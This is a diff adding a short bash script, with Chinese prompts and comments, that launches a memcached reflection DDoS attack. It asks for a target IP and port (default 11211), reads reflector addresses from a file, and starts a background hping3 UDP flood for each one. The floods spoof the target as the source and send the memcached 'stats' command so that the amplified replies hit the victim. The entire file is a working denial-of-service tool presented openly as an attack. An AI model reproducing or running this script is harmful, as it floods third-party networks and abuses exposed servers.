@@ -1,0 +1,49 @@
+#!/bin/bash
+
+# 提示用户输入目标 IP 地址
+read -p "请输入目标 IP 地址：" TARGET
+if [ -z "$TARGET" ]; then
+    echo "错误：未输入目标 IP 地址！"
+    exit 1
+fi
+
+# 提示用户输入目标端口（默认使用 11211 端口，若输入为空则采用默认值）
+read -p "请输入目标端口（默认：11211）：" PORT
+# 处理端口输入，若为空则设置为默认值 11211
+if [ -z "$PORT" ]; then
+    PORT=11211
+    echo "未输入端口，使用默认端口：$PORT"
+else
+    # 使用 grep 检查是否为数字
+    if echo "$PORT" | grep -qE '^[0-9]+$'; then
+        # 是数字，继续检查范围
+        if [ "$PORT" -lt 1 ] || [ "$PORT" -gt 65535 ]; then
+            echo "错误：端口必须是 1-65535 之间的数字！"
+            exit 1
+        fi
+    else
+        echo "错误：端口必须是 1-65535 之间的数字！"
+        exit 1
+    fi
+    echo "目标端口设置为：$PORT"
+fi
+
+echo "目标 IP 设置为：$TARGET"
+echo "开始从 getserver 文件读取反射源 IP..."
+
+# 检查反射源文件是否存在
+if [ ! -f "getserver" ]; then
+    echo "错误：反射源文件 getserver 不存在！"
+    exit 1
+fi
+
+# 逐行读取反射源并后台运行 hping3（使用用户输入的端口）
+while read -r reflector; do
+    echo "正在使用反射源 $reflector 攻击 $TARGET:$PORT"
+    hping3 -2 -p "$PORT" --flood --rand-source -d 4 --data "stats" -a "$TARGET" "$reflector" &
+done < getserver
+
+echo "所有攻击线程已启动，按 Ctrl+C 终止脚本（或输入任意键强制退出）..."
+read -r  # 阻塞等待用户输入
+pkill hping3  # 杀死所有后台的 hping3 进程
+echo "已终止所有攻击线程"
